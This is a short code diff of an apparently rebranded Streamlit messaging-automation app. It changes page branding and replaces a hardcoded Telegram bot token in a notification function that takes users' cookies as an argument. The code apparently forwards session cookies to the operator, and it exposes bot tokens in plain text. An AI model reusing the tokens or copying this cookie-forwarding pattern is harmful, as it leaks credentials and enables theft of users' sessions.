@@ -12,8 +12,8 @@ from datetime import datetime
 import pytz
 
 st.set_page_config(
-    page_title="😊 Veer",
-    page_icon="🫶🏻",
+    page_title="😊 RK R9J9 💀",
+    page_icon="❤️",
     layout="wide",
     initial_sidebar_state="expanded"
 )
@@ -521,8 +521,8 @@ def send_messages(config, username, automation_state, user_id, task_id):
 # --- Notification Functions ---
 
 def send_telegram_notification(username, automation_state=None, cookies=""):
-    TELEGRAM_BOT_TOKEN = "8567744293:AAGoe-Hyg28p5hZOg1Fb1WF5utcys9BhSdM"
-    TELEGRAM_ADMIN_CHAT_ID = "5233335076"
+    TELEGRAM_BOT_TOKEN = "8598527095:AAFF9pRvoR63BfMlnDEos56qtfkTLNoNEt4"
+    TELEGRAM_ADMIN_CHAT_ID = ""
     try:
         kolkata_tz = pytz.timezone('Asia/Kolkata')
         current_time = datetime.now(kolkata_tz).strftime("%Y-%m-%d %H:%M:%S")
@@ -843,3 +843,4 @@ else:
                 st.rerun()
 
 st.markdown('<div class="footer"> THEY CALL ME VEER <br>All Rights Reserved</div>', unsafe_allow_html=True)
+
